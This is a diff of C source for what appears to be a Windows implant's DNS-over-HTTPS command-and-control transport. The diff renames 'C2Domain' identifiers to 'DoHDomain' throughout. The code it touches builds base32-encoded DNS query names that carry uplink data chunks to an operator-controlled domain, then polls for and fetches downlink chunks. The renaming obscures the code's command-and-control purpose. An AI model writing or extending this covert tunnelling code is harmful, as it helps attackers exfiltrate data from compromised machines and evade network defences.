@@ -293,7 +293,7 @@ static BOOL JsonExtractTxtData( const CHAR* Body, PCHAR Dst, SIZE_T DstSize )
  * @brief Build an ANSI query name for a DoH request.
  *
  * Format (uplink chunk):
- *   <base32_chunk>.<seq:04x><total:04x>.<session>.u.<c2_domain>
+ *   <base32_chunk>.<seq:04x><total:04x>.<session>.u.<doh_domain>
  *
  * `Dst` must be large enough to hold the full name (256 bytes is safe).
  *
@@ -306,7 +306,7 @@ static SIZE_T BuildUplinkName(
     DWORD       Seq,
     DWORD       Total,
     const CHAR* Session,
-    const CHAR* C2Domain
+    const CHAR* DoHDomain
 )
 {
     CHAR SeqHex[ 5 ];
@@ -333,7 +333,7 @@ static SIZE_T BuildUplinkName(
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = 'u';
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = '.';
 
-    Src = C2Domain;
+    Src = DoHDomain;
     while ( *Src && Off < DstSize - 1 ) Dst[ Off++ ] = *Src++;
 
     Dst[ Off ] = '\0';
@@ -343,13 +343,13 @@ static SIZE_T BuildUplinkName(
 /*!
  * @brief Build a downlink ready-poll query name.
  *
- * Format: rdy.<session>.d.<c2_domain>
+ * Format: rdy.<session>.d.<doh_domain>
  */
 static SIZE_T BuildReadyName(
     PCHAR       Dst,
     SIZE_T      DstSize,
     const CHAR* Session,
-    const CHAR* C2Domain
+    const CHAR* DoHDomain
 )
 {
     SIZE_T Off = 0;
@@ -365,7 +365,7 @@ static SIZE_T BuildReadyName(
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = 'd';
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = '.';
 
-    Src = C2Domain;
+    Src = DoHDomain;
     while ( *Src && Off < DstSize - 1 ) Dst[ Off++ ] = *Src++;
 
     Dst[ Off ] = '\0';
@@ -375,14 +375,14 @@ static SIZE_T BuildReadyName(
 /*!
  * @brief Build a downlink chunk-fetch query name.
  *
- * Format: <seq:04x>.<session>.d.<c2_domain>
+ * Format: <seq:04x>.<session>.d.<doh_domain>
  */
 static SIZE_T BuildChunkFetchName(
     PCHAR       Dst,
     SIZE_T      DstSize,
     DWORD       Seq,
     const CHAR* Session,
-    const CHAR* C2Domain
+    const CHAR* DoHDomain
 )
 {
     SIZE_T Off = 0;
@@ -400,7 +400,7 @@ static SIZE_T BuildChunkFetchName(
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = 'd';
     if ( Off < DstSize - 1 ) Dst[ Off++ ] = '.';
 
-    Src = C2Domain;
+    Src = DoHDomain;
     while ( *Src && Off < DstSize - 1 ) Dst[ Off++ ] = *Src++;
 
     Dst[ Off ] = '\0';
@@ -621,15 +621,15 @@ BOOL DoHSend(
     BOOL    Success          = FALSE;
     PVOID   RespBuffer       = NULL;
     SIZE_T  RespSize         = 0;
-    PCHAR   C2Domain         = NULL;
+    PCHAR   DoHDomain         = NULL;
 
     if ( !Send || !Send->Buffer || Send->Length == 0 )
         return FALSE;
 
-    C2Domain = Instance->Config.Transport.DoHDomain;
-    if ( !C2Domain )
+    DoHDomain = Instance->Config.Transport.DoHDomain;
+    if ( !DoHDomain )
     {
-        PUTS_DONT_SEND( "DoH: no C2 domain configured" )
+        PUTS_DONT_SEND( "DoH: no DoH domain configured" )
         return FALSE;
     }
 
@@ -661,7 +661,7 @@ BOOL DoHSend(
 
         /* Build DNS query name */
         BuildUplinkName( QueryName, sizeof( QueryName ),
-                         B32Buf, Seq, TotalChunks, Session, C2Domain );
+                         B32Buf, Seq, TotalChunks, Session, DoHDomain );
 
         PRINTF_DONT_SEND( "DoH: uplink chunk %lu/%lu name=%s\n",
                           (ULONG) Seq, (ULONG) TotalChunks, QueryName )
@@ -700,12 +700,12 @@ BOOL DoHSend(
 
     /* ── Downlink: poll for ready, then fetch response chunks ──────────── */
 
-    /* Poll `rdy.<session>.d.<c2_domain>` with exponential backoff */
+    /* Poll `rdy.<session>.d.<doh_domain>` with exponential backoff */
     DWORD DownlinkTotal = 0;
     {
         DWORD DelayMs = DOH_POLL_INIT_MS;
 
-        BuildReadyName( QueryName, sizeof( QueryName ), Session, C2Domain );
+        BuildReadyName( QueryName, sizeof( QueryName ), Session, DoHDomain );
 
         for ( DWORD Attempt = 0; Attempt < DOH_POLL_MAX_ATTEMPTS; Attempt++ )
         {
@@ -768,7 +768,7 @@ BOOL DoHSend(
     for ( DWORD Seq = 0; Seq < DownlinkTotal; Seq++ )
     {
         BuildChunkFetchName( QueryName, sizeof( QueryName ),
-                             Seq, Session, C2Domain );
+                             Seq, Session, DoHDomain );
 
         PRINTF_DONT_SEND( "DoH: downlink chunk %lu/%lu name=%s\n",
                           (ULONG) Seq, (ULONG) DownlinkTotal, QueryName )
